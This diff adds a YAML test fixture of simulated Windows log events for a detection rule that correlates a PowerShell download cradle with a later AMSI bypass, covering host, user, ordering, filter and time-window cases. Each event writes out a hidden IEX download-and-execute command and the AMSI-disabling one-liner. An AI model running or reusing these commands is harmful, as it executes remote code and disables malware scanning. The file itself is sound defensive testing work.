@@ -1,0 +1,167 @@
+rule_id: "8d5c2a19-4f7e-4b63-9c1a-7e3d5f8b2a14"
+type: correlation
+
+positive_sequences:
+  - name: "PowerShell cradle followed by AMSI bypass on same host and user within 90s"
+    source: "Simulated multi-stage Atomic Red Team T1059.001 -> T1685 chain"
+    events:
+      - offset_seconds: 0
+        logsource:
+          product: windows
+          category: process_creation
+        data:
+          Channel: "Microsoft-Windows-Sysmon/Operational"
+          EventID: 1
+          Computer: "WS-FIN-04.corp.example"
+          User: "CORP\\j.doe"
+          Image: "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+          OriginalFileName: "PowerShell.EXE"
+          ParentImage: "C:\\Windows\\System32\\cmd.exe"
+          CommandLine: "powershell.exe -NoP -W Hidden -c \"IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.42/stage1.ps1')\""
+      - offset_seconds: 90
+        logsource:
+          product: windows
+          category: ps_script
+        data:
+          Channel: "Microsoft-Windows-PowerShell/Operational"
+          EventID: 4104
+          Computer: "WS-FIN-04.corp.example"
+          User: "CORP\\j.doe"
+          ScriptBlockText: "[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true)"
+
+negative_sequences:
+  - name: "Cradle and AMSI bypass on DIFFERENT hosts (must not correlate)"
+    source: "Synthetic correlation group-by host isolation test"
+    rationale: "Events on distinct hosts must stay in separate correlation buckets."
+    events:
+      - offset_seconds: 0
+        logsource:
+          product: windows
+          category: process_creation
+        data:
+          Channel: "Microsoft-Windows-Sysmon/Operational"
+          EventID: 1
+          Computer: "WS-FIN-04.corp.example"
+          User: "CORP\\j.doe"
+          Image: "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+          OriginalFileName: "PowerShell.EXE"
+          CommandLine: "powershell.exe -NoP -c \"IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.42/stage1.ps1')\""
+      - offset_seconds: 60
+        logsource:
+          product: windows
+          category: ps_script
+        data:
+          Channel: "Microsoft-Windows-PowerShell/Operational"
+          EventID: 4104
+          Computer: "WS-DEV-09.corp.example"
+          User: "CORP\\j.doe"
+          ScriptBlockText: "[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true)"
+
+  - name: "Cradle and AMSI bypass on same host but DIFFERENT users (must not correlate)"
+    source: "Synthetic correlation group-by user isolation test"
+    rationale: "Events under distinct user accounts on a shared host must not correlate."
+    events:
+      - offset_seconds: 0
+        logsource:
+          product: windows
+          category: process_creation
+        data:
+          Channel: "Microsoft-Windows-Sysmon/Operational"
+          EventID: 1
+          Computer: "WS-FIN-04.corp.example"
+          User: "CORP\\j.doe"
+          Image: "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+          OriginalFileName: "PowerShell.EXE"
+          CommandLine: "powershell.exe -NoP -c \"IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.42/stage1.ps1')\""
+      - offset_seconds: 60
+        logsource:
+          product: windows
+          category: ps_script
+        data:
+          Channel: "Microsoft-Windows-PowerShell/Operational"
+          EventID: 4104
+          Computer: "WS-FIN-04.corp.example"
+          User: "CORP\\other.user"
+          ScriptBlockText: "[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true)"
+
+  - name: "Reversed order: AMSI bypass BEFORE download cradle (must not match temporal_ordered)"
+    source: "Synthetic temporal ordering verification test"
+    rationale: "temporal_ordered requires cradle first, then AMSI bypass."
+    events:
+      - offset_seconds: 0
+        logsource:
+          product: windows
+          category: ps_script
+        data:
+          Channel: "Microsoft-Windows-PowerShell/Operational"
+          EventID: 4104
+          Computer: "WS-FIN-04.corp.example"
+          User: "CORP\\j.doe"
+          ScriptBlockText: "[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true)"
+      - offset_seconds: 60
+        logsource:
+          product: windows
+          category: process_creation
+        data:
+          Channel: "Microsoft-Windows-Sysmon/Operational"
+          EventID: 1
+          Computer: "WS-FIN-04.corp.example"
+          User: "CORP\\j.doe"
+          Image: "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+          OriginalFileName: "PowerShell.EXE"
+          CommandLine: "powershell.exe -NoP -c \"IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.42/stage1.ps1')\""
+
+  - name: "SCCM-filtered cradle followed by AMSI bypass (filter must prevent correlation)"
+    source: "Synthetic externalized filter + correlation interaction test"
+    rationale: "When the first event is suppressed by filter_win_sccm_powershell.yml, the correlation must not fire."
+    events:
+      - offset_seconds: 0
+        logsource:
+          product: windows
+          category: process_creation
+        data:
+          Channel: "Microsoft-Windows-Sysmon/Operational"
+          EventID: 1
+          Computer: "WS-FIN-04.corp.example"
+          User: "NT AUTHORITY\\SYSTEM"
+          Image: "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+          OriginalFileName: "PowerShell.EXE"
+          ParentImage: "C:\\Windows\\CCM\\CcmExec.exe"
+          CommandLine: "powershell.exe -NoProfile -c \"IEX (New-Object Net.WebClient).DownloadString('https://sccm.corp.internal/scripts/compliance_check.ps1')\""
+      - offset_seconds: 60
+        logsource:
+          product: windows
+          category: ps_script
+        data:
+          Channel: "Microsoft-Windows-PowerShell/Operational"
+          EventID: 4104
+          Computer: "WS-FIN-04.corp.example"
+          User: "NT AUTHORITY\\SYSTEM"
+          ScriptBlockText: "[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true)"
+
+  - name: "Cradle and AMSI bypass separated by 10 minutes (> 5m timespan)"
+    source: "Synthetic correlation timespan window expiration test"
+    rationale: "Events outside the 5-minute temporal window must not trigger the correlation rule."
+    events:
+      - offset_seconds: 0
+        logsource:
+          product: windows
+          category: process_creation
+        data:
+          Channel: "Microsoft-Windows-Sysmon/Operational"
+          EventID: 1
+          Computer: "WS-FIN-04.corp.example"
+          User: "CORP\\j.doe"
+          Image: "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+          OriginalFileName: "PowerShell.EXE"
+          CommandLine: "powershell.exe -NoP -c \"IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.42/stage1.ps1')\""
+      - offset_seconds: 600
+        logsource:
+          product: windows
+          category: ps_script
+        data:
+          Channel: "Microsoft-Windows-PowerShell/Operational"
+          EventID: 4104
+          Computer: "WS-FIN-04.corp.example"
+          User: "CORP\\j.doe"
+          ScriptBlockText: "[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true)"
